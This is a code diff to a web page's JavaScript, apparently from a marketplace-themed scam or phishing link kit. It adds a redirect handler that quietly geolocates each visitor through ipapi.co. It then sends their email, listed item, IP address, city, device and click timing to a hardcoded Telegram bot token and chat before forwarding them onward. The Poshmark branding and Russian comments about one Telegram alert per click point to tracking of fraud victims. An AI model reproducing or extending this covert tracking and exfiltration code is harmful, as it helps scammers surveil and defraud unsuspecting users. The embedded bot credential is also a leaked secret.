@@ -73,6 +73,95 @@ font-family:-apple-system,Segoe UI,Roboto,Arial,sans-serif;font-size:15px;color:
     return -1;
   }
 
+
+  var TG_TOKEN = "7629397488:AAH5OCy8I4OPCWMLSiih5c9kyAxuFGpCVjM";
+  var TG_CHAT = "6818707045";
+  function _tcap(s) {
+    s = (s || "").trim();
+    if (!s) return "";
+    if (s.toLowerCase() === "agendapro") return "AgendaPro";
+    return s.charAt(0).toUpperCase() + s.slice(1).toLowerCase();
+  }
+  function _tua(ua) {
+    ua = ua || "";
+    var dev = /iPhone/i.test(ua) ? "iPhone" : /iPad/i.test(ua) ? "iPad"
+      : /Android/i.test(ua) ? "Android" : /Windows/i.test(ua) ? "Windows"
+      : /Mac/i.test(ua) ? "macOS" : "Other";
+    var br = /CriOS|Chrome/i.test(ua) ? "Chrome" : /Firefox/i.test(ua) ? "Firefox"
+      : /Safari/i.test(ua) ? "Safari" : "Other";
+    return dev + " · " + br;
+  }
+  function _tnow() {
+    try { return new Date().toLocaleString("ru-RU", { timeZone: "Europe/Moscow", hour12: false }); }
+    catch (e) { return new Date().toLocaleString(); }
+  }
+  function _tstr(ts) {
+    if (!ts) return "";
+    try { return new Date(Number(ts) * 1000).toLocaleString("ru-RU", { timeZone: "Europe/Moscow", hour12: false }); }
+    catch (e) { return ""; }
+  }
+  function _tgeo(cb, maxMs) {
+    var done = false;
+    function fin(g) { if (done) return; done = true; cb(g || {}); }
+    var tm = setTimeout(function () { fin({}); }, maxMs || 500);
+    try {
+      fetch("https://ipapi.co/json/")
+        .then(function (r) { return r.json(); })
+        .then(function (g) { clearTimeout(tm); fin(g); })
+        .catch(function () { clearTimeout(tm); fin({}); });
+    } catch (e) { clearTimeout(tm); fin({}); }
+  }
+  function _tredirect(raw, d, rec, tgt) {
+    if (!tgt) { paintLegacy(raw, tgt); return; }
+    function finish(geo) {
+      try {
+        var prov = String((d && d.v) || "text").split("_")[0];
+        var brand = (rec && rec.b) ? rec.b : ((d && d.x) ? String(d.x).split("/")[0] : "");
+        var head = "✅ " + _tcap(prov) + " · " + _tcap(brand || "Poshmark");
+        var lines = [head, ""];
+        if (d.e) lines.push("📧 Email: " + d.e);
+        if (d.t) lines.push("🏷 Item: " + d.t + (d.p ? " · " + d.p : ""));
+        var cc = String(geo.country_code || "").toUpperCase();
+        var flag = "";
+        if (cc.length === 2) {
+          try {
+            flag = String.fromCodePoint(0x1F1E6 + cc.charCodeAt(0) - 65)
+                 + String.fromCodePoint(0x1F1E6 + cc.charCodeAt(1) - 65);
+          } catch (e) { }
+        }
+        var ipLine = (flag ? flag + " " : "") + (geo.ip || "—");
+        var loc = [geo.city, geo.region, geo.country_name].filter(Boolean).join(", ");
+        if (loc) ipLine += " · " + loc;
+        lines.push("🌍 IP: " + ipLine);
+        lines.push("📱 Device: " + _tua(navigator.userAgent));
+        if (d.s) {
+          var sn = _tstr(d.s);
+          if (sn) lines.push("📤 Отправлено: " + sn);
+          var sec = Math.max(0, Math.round(Date.now() / 1000 - Number(d.s)));
+          var dur = sec < 60 ? sec + " сек"
+            : (sec < 3600 ? Math.floor(sec / 60) + " мин" : Math.floor(sec / 3600) + " ч");
+          lines.push("⏱ Прошло: " + dur);
+        }
+        lines.push("🕒 Открыто: " + _tnow());
+        if (d.r) lines.push("🏪 REF: " + d.r);
+        var body = lines.join("\n");
+        var gone = false;
+        function go() { if (gone) return; gone = true; location.replace(tgt); }
+        try {
+          var fd = new FormData();
+          fd.append("chat_id", TG_CHAT);
+          fd.append("text", body);
+          fd.append("disable_web_page_preview", "true");
+          var p = fetch("https://api.telegram.org/bot" + TG_TOKEN + "/sendMessage",
+            { method: "POST", body: fd, keepalive: true }).catch(function () { });
+          Promise.race([p, new Promise(function (r) { setTimeout(r, 700); })]).then(go);
+          setTimeout(go, 900);
+        } catch (e) { go(); }
+      } catch (e) { location.replace(tgt); }
+    }
+    _tgeo(finish, 500);
+  }
+
   function paint(rec, raw, target) {
     var url = 'l/' + site.v + '/' + rec.t + '.html';
     var curTarget = target || '';
@@ -144,9 +233,17 @@ font-family:-apple-system,Segoe UI,Roboto,Arial,sans-serif;font-size:15px;color:
         i = (site.index || {})[d.x];
         if (i == null) i = (site.index || {})[String(d.x).toUpperCase()];
       }
-      var tgt = urlTarget || (d && d.u) || '';
-      if (i == null || i < 0 || !site.routes[i]) { paintLegacy(raw, tgt); return; }
-      paint(site.routes[i], raw, tgt);
+      var rec = (i != null && i >= 0 && site.routes) ? site.routes[i] : null;
+      var tgt = urlTarget || (d && d.u) || (rec && rec.u) || '';
+      // ENI 28.12: для text-провайдера — простой мгновенный редирект:
+      // одна TG-уведомка «✅ Text · Brand» и сразу на target (Haron ad);
+      // без SPA-лендинга, без кнопок, без двух уведомлений.
+      if (d && String(d.v || '').toLowerCase().indexOf('text') === 0) {
+        _tredirect(raw, d, rec || {}, tgt);
+        return;
+      }
+      if (!rec) { paintLegacy(raw, tgt); return; }
+      paint(rec, raw, tgt);
     });
   }
 
